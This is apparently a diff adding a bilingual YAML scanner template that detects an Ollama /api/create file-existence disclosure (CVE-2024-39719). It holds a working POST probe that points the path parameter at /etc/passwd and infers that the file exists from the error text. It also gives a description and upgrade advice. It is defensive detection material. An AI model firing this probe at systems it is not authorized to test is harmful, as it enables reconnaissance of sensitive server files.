@@ -1,0 +1,68 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-ollama-create-file-leak
+CVEId: CVE-2024-39719
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /api/create
+    Headers: 'Content-Type: application/json'
+    PostData: '{"name":"ts7f3a9c2e8b1d4p6","path":"/etc/passwd"}'
+    AdditionalParams: ''
+    Remark: 用 path 指向 /etc/passwd 触发存在性判断，只读不写
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      command must be one of
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: '5.3'
+Fingerprint: ''
+Lang: [go]
+Tags: [info-leak, unauth]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Ollama /api/create 文件存在性泄露漏洞 CVE-2024-39719
+    Description: |
+      Ollama（0.1.33/0.1.34 暴露 REST API 时）的 /api/create 接口接受
+      path 参数直接读取本地文件内容做解析，攻击者可探测任意文件是否存在，
+      进而枚举服务器敏感文件（为 CVE-2024-37032 等利用提供信息）。
+      判定依据：path 指向 /etc/passwd 时，文件存在则返回
+      "command must be one of ..." 错误（进入 modelfile 解析），文件不存在
+      则返回 "no such file or directory"；该差异为确定性判定，且本请求
+      只读不写，无破坏性。已知边界：接口未对公网暴露时不可达。
+    Solution: |
+      升级 Ollama 至 0.1.34 之后修复版本；不要将 11434 端口暴露到
+      公网或不可信网络。
+  en:
+    Name: Ollama /api/create File Existence Disclosure CVE-2024-39719
+    Description: |
+      Ollama (versions 0.1.33/0.1.34 with REST API exposed) /api/create
+      accepts a path parameter and reads the referenced local file, letting
+      attackers probe the existence of arbitrary files (useful for
+      CVE-2024-37032 style exploitation).
+      Detection: with path=/etc/passwd an existing file yields the
+      "command must be one of ..." error while a missing file yields
+      "no such file or directory"; this difference is deterministic and the
+      request is read-only.
+      Known limitation: not reachable when the API is not exposed.
+    Solution: |
+      Upgrade Ollama beyond 0.1.34; do not expose port 11434 to public or
+      untrusted networks.
